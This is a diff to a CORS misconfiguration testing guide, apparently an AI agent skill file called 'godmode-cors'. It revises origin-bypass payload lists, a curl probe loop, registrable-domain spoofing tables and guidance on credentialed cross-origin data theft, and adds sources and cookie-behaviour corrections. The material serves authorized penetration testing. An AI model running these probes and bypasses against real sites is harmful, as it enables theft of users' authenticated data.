@@ -1,8 +1,8 @@
 ---
 name: godmode-cors
 description: "CORS misconfiguration testing for authorized web/API engagements: detect and exploit reflected/arbitrary origin reflection, null-origin trust (sandboxed iframe), trusted-subdomain and regex/prefix/suffix allowlist flaws, protocol/port-insensitive matching, wildcard+credentials reflection bugs, and the interplay with Access-Control-Allow-Credentials. Covers credentialed cross-origin data theft, chaining a vulnerable or XSS'd subdomain, CORS-assisted CSRF, Private Network Access / DNS-rebinding to internal services, and the limits SameSite-Lax defaults impose. Load when a response carries Access-Control-Allow-Origin, when an API is read cross-origin with credentials, or when triaging a suspected CORS flaw. Companion arsenal.md (origin-probe + PoC set) and bypasses.md (comparator-flaw tree)."
-version: "1.1.0"
-last_verified: "2026-12-25"
+version: "1.2.0"
+last_verified: "2026-12-31"
 category: web
 surface: "Web application / API (cross-origin)"
 severity: high
@@ -28,9 +28,8 @@ cwe:
   - CWE-346
 owasp:
   - "A05:2021"
+  - "A02:2025"
   - "WSTG-CLNT-07"
-capec:
-  - CAPEC-141
 tools:
   - burp-suite
   - corsy
@@ -70,12 +69,21 @@ sources:
     kind: docs
   - title: "NVD — CVE-2025-53092 (Strapi CORS origin reflection)"
     url: "https://nvd.nist.gov/vuln/detail/CVE-2025-53092"
-    date: "2025"
+    date: "2025-10"
     kind: cve
   - title: "NVD — CVE-2025-62523 (PILOS origin reflection with ACAC:true)"
     url: "https://nvd.nist.gov/vuln/detail/CVE-2025-62523"
-    date: "2025"
+    date: "2025-10"
     kind: cve
+  - title: "Fetch Standard — CORS protocol and credentials mode"
+    url: "https://fetch.spec.whatwg.org/#http-cors-protocol"
+    kind: standard
+  - title: "Starlette — CORSMiddleware source (origin mirroring with allow_credentials)"
+    url: "https://github.com/encode/starlette/blob/master/starlette/middleware/cors.py"
+    kind: tool
+  - title: "MDN — Third-party cookies"
+    url: "https://developer.mozilla.org/en-US/docs/Web/Privacy/Guides/Third-party_cookies"
+    kind: docs
 ---
 
 # CORS Misconfiguration — Offensive Testing Methodology
@@ -112,12 +120,13 @@ Origin permutations to try (each tells you a different flaw class):
 ```text
 Origin: https://evil.test                      -> arbitrary reflection
 Origin: null                                   -> null trusted
-Origin: https://target.example.evil.test       -> suffix/contains flaw (your domain contains target)
-Origin: https://evil-target.example            -> prefix flaw (startswith target)
+Origin: https://target.example.evil.test       -> prefix/contains flaw: startsWith("https://target.example") or contains()
+Origin: https://eviltarget.example             -> suffix flaw: endsWith("target.example") with no leading dot
 Origin: https://sub.target.example             -> any-subdomain trust (then find/plant XSS there)
 Origin: http://target.example                  -> protocol downgrade accepted (http vs https)
 Origin: https://target.example:1337            -> port-insensitive matching
-Origin: https://nottarget.example              -> regex dot-not-escaped (target[x]example)
+Origin: https://nottarget.example              -> suffix/unanchored check (same class as eviltarget.example)
+Origin: https://targetxexample.evil.test       -> unescaped dot in an unanchored regex (target.example)
 ```
 
 Automate with Burp (match/replace the Origin + Logger) or a dedicated scanner:
@@ -157,9 +166,10 @@ curl -sD - -o /dev/null https://api.target.example/me \
 ### Regex/allowlist flaw triage
 
 ```text
-Accepts https://evil-target.example     -> startsWith("https://target") style check
-Accepts https://target.example.evil.test-> endsWith(".target.example")? no -> contains("target.example")
-Accepts https://nottarget.example       -> regex "target\.example" without anchors / unescaped dot
+Accepts https://eviltarget.example      -> endsWith("target.example") (suffix check without a leading dot)
+Accepts https://target.example.evil.test-> startsWith("https://target.example") (prefix) or contains("target.example")
+Accepts https://nottarget.example       -> suffix check or regex "target\.example" without a leading anchor
+Accepts https://targetxexample.evil.test-> regex with an unescaped dot and no anchors
 Accepts http://target.example           -> protocol not pinned (downgrade)
 Accepts https://target.example:1234      -> port stripped before compare
 ```
@@ -220,12 +230,16 @@ This upgrades a "mild" subdomain XSS into full authenticated-data theft on the m
 
 ### Regex/prefix/suffix flaw with a registrable domain
 
-If the check is `origin.endsWith("target.example")` or a contains/startsWith, register/stand up the matching domain and serve the PoC from it:
+If the check is a prefix (`startsWith`), suffix (`endsWith`) or substring (`contains`) match, register or stand up the matching domain and serve the PoC from it:
 
 ```text
-contains("target.example")   -> https://target.example.attacker-lab.test  (you own attacker-lab.test)
-startsWith("https://target") -> https://target.attacker-lab.test
-unescaped-dot regex          -> https://targetxexample.attacker-lab.test
+startsWith("https://target.example") -> https://target.example.attacker-lab.test  (you own attacker-lab.test)
+startsWith("https://target")         -> https://target.attacker-lab.test
+endsWith("target.example")           -> https://attackertarget.example (register a name ending in the target's
+                                        registrable domain, e.g. attackertarget.com for target.com)
+endsWith(".target.example")          -> not registrable; needs a real subdomain (XSS/takeover chain above)
+contains("target.example")           -> either of the first and third forms
+unescaped-dot regex                  -> https://targetxexample.attacker-lab.test (if also unanchored)
 ```
 
 Then run the credentialed-fetch PoC from that origin.
@@ -244,9 +258,9 @@ Curated origin-probe set and credentialed-read PoCs. The **full set** — every 
 ```bash
 # Origin-reflection probe matrix (each row targets a different validator flaw):
 H='-H Cookie:session=<test>'; U=https://api.target.example/me
-for O in https://evil.test null https://target.example.evil.test https://evil-target.example \
+for O in https://evil.test null https://target.example.evil.test https://eviltarget.example \
          https://sub.target.example http://target.example https://target.example:1337 \
-         https://nottarget.example https://target.example.evil.test; do
+         https://nottarget.example https://targetxexample.evil.test; do
   echo "== $O"; curl -sD - -o /dev/null $U -H "Origin: $O" $H | grep -i 'access-control-allow'
 done
 # Win condition: ACAO echoes YOUR controllable origin AND ACAC: true
@@ -268,8 +282,9 @@ fetch('https://api.target.example/me',{credentials:'include'})
 
 ```text
 # 3. Registrable-domain PoCs by comparator flaw (host the fetch PoC on the matching origin):
-contains("target.example")     -> https://target.example.attacker-lab.test
+startsWith/contains            -> https://target.example.attacker-lab.test
 startsWith("https://target")   -> https://target.attacker-lab.test
+endsWith("target.example")     -> https://attackertarget.example (registrable look-alike)
 unescaped-dot regex target.ex  -> https://targetxexample.attacker-lab.test
 any *.target.example trusted   -> chain subdomain XSS/takeover (see arsenal.md / godmode-xss)
 ```
@@ -286,13 +301,13 @@ Keep this table dated and sourced; refresh on every `last_verified` bump.
 | ongoing | **Null-origin trust** exploited from a sandboxed iframe / `data:`/`blob:` document | Servers allowlisting the literal `null` | HackTricks CORS; PortSwigger |
 | ongoing | **Prefix/suffix/unanchored-regex allowlist flaws** — register/host a matching domain | Hand-rolled origin validation | Intigriti CORS guide (2025) |
 | ongoing | **Trusted-subdomain chaining** — subdomain XSS/takeover → read main API with creds | Any-subdomain allowlists | PortSwigger; Intigriti |
-| ongoing | **Impact context: SameSite=Lax defaults** reduce cookie-based CORS exploitability — but token/`Authorization`-header auth and non-cookie creds remain fully exposed | Modern browsers | Intigriti note; verify per target |
+| ongoing | **Impact context: cookies are the deciding factor.** A cross-site `fetch(..., {credentials:'include'})` only carries cookies marked `SameSite=None; Secure`, and Safari and Firefox block or partition third-party cookies by default. Same-site origins (a trusted subdomain you chain) still get `Lax`/`Strict` cookies. Bearer tokens in an `Authorization` header are **not** attached by the browser, so a reflected origin alone does not expose a token-auth API; HTTP Basic/NTLM/Negotiate and TLS client certificates are browser-managed credentials and are sent | Modern browsers | Fetch Standard (credentials mode); MDN third-party cookies; verify per target |
 | 2025 | **CVE-2025-53092** — Strapi (< 5.20.0) default CORS middleware reflects the `Origin` header without validation → sensitive data exposure; fix = explicit origin allowlist | Strapi CMS APIs | NVD/vendor advisory (verify version) |
 | 2025 | **CVE-2025-62523** — PILOS (< 4.8.0) reflects `Origin` while `ACAC: true` → credentialed cross-origin API read | PILOS | NVD (verify) |
 | 2025 | **CVE-2025-51605** — Shopizer 3.2.7 reflects client `Origin` into ACAO with credentials enabled | Shopizer e-commerce | NVD (verify) |
 | 2024 | **CVE-2024-8024** — Youdao QAnything 1.4.1 accepts arbitrary `Origin` + returns `ACAC: true` | QAnything | NVD (verify) |
 | 2025 | **CVE-2025-25234** — Omnissa UAG CORS bypass lets a network-adjacent actor bypass admin-configured CORS to reach sensitive networks | Omnissa Unified Access Gateway | vendor advisory (verify) |
-| recurring | **Framework wildcard+credentials reflection** — e.g. Starlette `CORSMiddleware` with `allow_origins=['*']` + `allow_credentials=True` reflects the request `Origin` (not literal `*`), producing an exploitable credentialed read | FastAPI/Starlette and similar middleware defaults | GitHub Advisory (verify exact ID/version) |
+| recurring | **Framework wildcard+credentials reflection** — e.g. Starlette `CORSMiddleware` with `allow_origins=['*']` + `allow_credentials=True` reflects the request `Origin` (not literal `*`), producing an exploitable credentialed read | FastAPI/Starlette and similar middleware | Documented behaviour, not a CVE: `starlette/middleware/cors.py` mirrors the `Origin` when `"*"` is allowed together with `allow_credentials=True` |
 
 Do not invent CVE numbers; cite the vendor advisory for any product-specific CORS CVE. The 2024–2025 pattern is identical across products: **echoing an arbitrary `Origin` while `Access-Control-Allow-Credentials: true`** — exactly the crown-jewel finding. Confirm the version and advisory before citing.
 
@@ -308,8 +323,9 @@ Origin-validation bypasses, each tied to the comparator flaw it exploits. The **
 - null via sandboxed iframe / data: / blob: when explicit origins are rejected
 - protocol downgrade (http://) if only the host is compared
 - added port (:1337) if the comparator strips ports
-- parent-domain suffix:   https://target.example.attacker-lab.test (endsWith/contains)
-- prefix:                 https://target.attacker-lab.test         (startsWith)
+- prefix match:           https://target.example.attacker-lab.test (startsWith/contains)
+- shorter prefix:         https://target.attacker-lab.test         (startsWith("https://target"))
+- suffix match:           https://attackertarget.example           (endsWith without a leading dot)
 - unescaped-dot regex:    https://targetxexample.attacker-lab.test
 - unicode/case tricks only if the comparator is case/representation-insensitive (rare; verify)
 - for allowlists keyed on a reflected header other than Origin (e.g. Referer), test that header too
@@ -346,7 +362,7 @@ Always confirm the exact comparison logic empirically — CORS validators differ
 ```text
 # 1. Pick endpoints returning sensitive authenticated data.
 # 2. curl with Origin permutations; read ACAO + ACAC:
-#    evil.test | null | target.example.evil.test | evil-target.example | sub.target.example | http:// | :port
+#    evil.test | null | target.example.evil.test | eviltarget.example | sub.target.example | http:// | :port
 # 3. Reflects your origin + ACAC:true? -> HIGH. Build fetch(credentials:'include') PoC on your origin.
 # 4. null trusted? -> sandboxed iframe PoC. Subdomain trusted? -> chain subdomain XSS/takeover.
 # 5. Exfil ONE benign field from YOUR test account to YOUR collector; screenshot headers + hit.
@@ -357,14 +373,14 @@ Always confirm the exact comparison logic empirically — CORS validators differ
 
 - **`ACAO: *` cannot carry credentials** — a wildcard with no `ACAC: true` is usually low/no impact. Don't report it as critical without the credentialed-read path.
 - **No credentials reflected = limited impact** unless the endpoint leaks secrets even unauthenticated.
-- **SameSite=Lax defaults** mean cookie-based CORS theft may silently fail in modern browsers — but `Authorization`-header/token auth, `SameSite=None`, and non-cookie creds remain exploitable; test the target's actual auth model and browser.
+- **Check which credentials the browser will attach.** A cross-site credentialed `fetch` sends only `SameSite=None; Secure` cookies (and Safari/Firefox block or partition third-party cookies by default), plus browser-managed HTTP auth (Basic/NTLM/Negotiate) and TLS client certificates. A bearer token kept in JS memory or `localStorage` is **not** sent automatically, so origin reflection on a token-only API is low impact unless you can obtain the token another way. A chained same-site subdomain gets `Lax`/`Strict` cookies too. Test the real auth model in the browser your victim would use.
 - **Preflight matters:** non-simple requests trigger an `OPTIONS` preflight; the server must also reflect your origin on the preflight or the real request is blocked — test both.
 - **Confirm the comparator empirically** — framework CORS middlewares behave very differently; don't assume a bypass works without the response proving it.
 - **Exfiltrate only to your own infrastructure** and only your test data — pulling real users' data is out of scope and harmful.
 
 ## Key References
 
-- CWE-942 (permissive cross-domain policy), CWE-346 (origin validation error); OWASP A05:2021; WSTG-CLNT-07; CAPEC-141; ATT&CK T1190.
+- CWE-942 (permissive cross-domain policy), CWE-346 (origin validation error); OWASP A05:2021 / A02:2025 Security Misconfiguration; WSTG-CLNT-07; ATT&CK T1190.
 - PortSwigger Web Security Academy — CORS — https://portswigger.net/web-security/cors
 - PortSwigger Research — Exploiting CORS misconfigurations for Bitcoins and bounties — https://portswigger.net/research/exploiting-cors-misconfigurations-for-bitcoins-and-bounties
 - OWASP WSTG — Testing CORS — https://owasp.org/www-project-web-security-testing-guide/
@@ -372,3 +388,6 @@ Always confirm the exact comparison logic empirically — CORS validators differ
 - HackTricks — CORS misconfigurations & bypass — https://book.hacktricks.xyz/pentesting-web/cors-bypass
 - GitHub Security — Localhost dangers: CORS and DNS rebinding — https://github.blog/security/application-security/localhost-dangers-cors-and-dns-rebinding/
 - MDN — Cross-Origin Resource Sharing — https://developer.mozilla.org/en-US/docs/Web/HTTP/CORS
+- Fetch Standard — CORS protocol and credentials — https://fetch.spec.whatwg.org/#http-cors-protocol
+- MDN — Third-party cookies — https://developer.mozilla.org/en-US/docs/Web/Privacy/Guides/Third-party_cookies
+- Starlette — CORSMiddleware source — https://github.com/encode/starlette/blob/master/starlette/middleware/cors.py
